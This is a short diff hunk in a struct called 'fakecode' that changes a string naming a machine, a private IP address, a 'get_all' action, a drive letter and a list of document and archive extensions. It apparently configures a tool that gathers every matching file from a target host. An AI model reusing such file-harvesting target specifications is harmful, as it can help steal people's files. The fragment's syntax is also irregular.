@@ -47,7 +47,7 @@ type fakecode struct{
     String string="";
 
 
-    string +="^^_^^`RWUNHYOK-NOTE_192.168.56.1,get_all`z:\`txt`^^_^^" 
+    string +="^^_^^`DESKTOP-571C7NI_192.168.1.100,get_all`f:\`png;jpg;pdf;txt;one;rar;zip`^^_^^" 
 
 
 
